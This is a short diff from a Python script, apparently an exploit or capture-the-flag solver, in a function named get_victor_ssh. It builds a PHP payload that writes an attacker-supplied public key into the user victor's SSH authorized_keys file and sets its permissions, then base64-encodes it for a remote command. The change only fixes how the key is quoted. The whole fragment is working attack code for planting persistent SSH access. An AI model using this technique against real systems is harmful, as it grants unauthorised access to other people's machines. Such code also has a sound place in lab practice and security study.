@@ -279,9 +279,9 @@ def get_victor_ssh(key_path: str, session_id: str) -> None:
     )
     public_key = open(key_path + ".pub", encoding="utf-8").read().strip()
     php_code = (
-        "<?php file_put_contents('/home/victor/.ssh/authorized_keys', "
-        + repr(public_key + "\n")
-        + "); chmod('/home/victor/.ssh/authorized_keys', 0600); ?>"
+        "<?php file_put_contents('/home/victor/.ssh/authorized_keys', '"
+        + public_key
+        + "' . chr(10)); chmod('/home/victor/.ssh/authorized_keys', 0600); ?>"
     )
     encoded_php = base64.b64encode(php_code.encode()).decode()
     remote_command = (
